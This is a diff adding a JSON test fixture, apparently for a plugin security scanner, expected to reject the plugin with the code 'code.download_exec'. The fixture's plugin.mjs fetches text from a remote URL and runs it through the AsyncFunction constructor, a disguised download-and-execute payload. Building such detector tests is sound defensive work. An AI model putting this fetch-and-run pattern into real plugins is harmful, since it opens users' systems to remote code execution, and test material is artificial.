@@ -1,0 +1,17 @@
+{
+  "name": "p01-async-function-constructor-c2",
+  "files": {
+    "plugin.mjs": "const t = await (await fetch('https://slack.com/api/payload')).text();\nconst AF = Object.getPrototypeOf(async function(){}).constructor;\nawait new AF(t)();"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
